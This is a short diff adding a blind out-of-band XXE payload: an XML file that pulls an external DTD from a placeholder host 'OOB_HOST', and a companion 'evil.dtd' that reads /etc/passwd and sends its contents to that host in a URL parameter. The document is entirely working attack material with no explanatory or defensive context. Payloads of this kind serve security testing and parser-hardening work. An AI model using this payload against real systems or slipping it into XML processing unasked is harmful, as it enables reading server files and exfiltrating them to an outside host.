@@ -1,0 +1,13 @@
+<!-- blind.xml -->
+<?xml version="1.0"?>
+<!DOCTYPE test [
+  <!ENTITY % remote SYSTEM "http://OOB_HOST/evil.dtd">
+  %remote;
+]>
+<test><title>XXE</title></test>
+
+<!-- evil.dtd (served from collaborator) -->
+<!ENTITY % f SYSTEM "file:///etc/passwd">
+<!ENTITY % s "<!ENTITY exfil SYSTEM 'http://OOB_HOST/?d=%f;'>">
+%s;
+<test>&exfil;</test>
